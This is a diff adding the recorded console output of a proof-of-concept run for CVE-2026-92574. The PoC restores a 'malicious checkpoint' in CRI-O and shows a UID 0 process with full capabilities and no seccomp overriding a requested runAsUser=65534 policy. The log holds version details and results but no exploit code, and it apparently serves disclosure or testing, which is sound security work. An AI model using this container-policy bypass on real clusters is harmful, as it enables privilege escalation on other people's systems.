@@ -1,0 +1,22 @@
+$ ./run
+[*] CVE-2026-92574 security-context bypass PoC
+[*] CRI-O commit: dcd680fd83e792a9b625d38cc03c609722bd0baf
+[*] runc: runc version 1.1.5+ds1
+[*] CRIU: Version: 3.17.1
+[*] Kernel: 7.0.12-linuxkit
+[+] malicious checkpoint created from a privileged UID 0 process
+
+=== Destination CRI request reflected in OCI spec ===
+requested uid: 65534
+requested no_new_privileges: true
+requested capability entries: 0 (drop ALL)
+requested seccomp default action: SCMP_ACT_ERRNO (RuntimeDefault)
+
+=== Restored process state from /proc/self/status ===
+Uid:	0	0	0	0
+CapEff:	000001ffffffffff
+NoNewPrivs:	0
+Seccomp:	0
+
+[PASS] restored UID 0 bypassed the destination runAsUser=65534 policy
+
